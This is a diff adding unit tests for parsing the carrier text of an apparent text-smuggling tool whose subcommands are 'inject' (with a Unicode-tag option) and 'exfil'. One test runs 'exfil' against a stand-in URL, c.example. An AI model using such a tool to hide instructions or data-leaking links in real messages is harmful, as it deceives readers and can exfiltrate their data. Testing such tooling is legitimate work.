@@ -952,6 +952,45 @@ class TestCarrierParsing(unittest.TestCase):
             es.parse_carrier("not-a-codepoint")
 
 
+class TestCarrierText(unittest.TestCase):
+    """`inject -c` / `exfil -c` take visible text, but a bare codepoint is
+    substituted so `-c U+1F680` means the rocket, not the literal string."""
+
+    def test_codepoint_forms_are_substituted(self):
+        for form in ("U+1F680", "u+1f680", "0x1F680", "0X1f680"):
+            with self.subTest(form=form):
+                self.assertEqual(es.parse_carrier_text(form), "\U0001F680")
+
+    def test_plain_text_is_left_alone(self):
+        for text in ("Dear Bob,", "Great work today", "U+1F680 is a rocket"):
+            with self.subTest(text=text):
+                self.assertEqual(es.parse_carrier_text(text), text)
+
+    def test_a_literal_emoji_is_left_alone(self):
+        self.assertEqual(es.parse_carrier_text("\U0001F680"), "\U0001F680")
+
+    def test_bad_codepoint_is_rejected(self):
+        import argparse
+        with self.assertRaises(argparse.ArgumentTypeError):
+            es.parse_carrier_text("U+ZZZZ")
+
+    def test_cli_substitutes_a_codepoint_carrier(self):
+        rc, out, _ = _cli(["inject", "-v", "tag", "-c", "U+1F680", "x"])
+        self.assertEqual(rc, 0)
+        self.assertTrue(out.startswith("\U0001F680"))
+
+    def test_cli_keeps_a_sentence_carrier(self):
+        rc, out, _ = _cli(["inject", "-v", "tag", "-c", "Dear Bob,", "x"])
+        self.assertEqual(rc, 0)
+        self.assertTrue(out.startswith("Dear Bob,"))
+
+    def test_exfil_accepts_a_codepoint_carrier(self):
+        rc, out, _ = _cli(["exfil", "--url", "https://c.example/x",
+                           "-c", "U+1F680"])
+        self.assertEqual(rc, 0)
+        self.assertTrue(out.startswith("\U0001F680"))
+
+
 class TestFragment(unittest.TestCase):
     CARRIER = " ".join("word%d" % i for i in range(60))
 
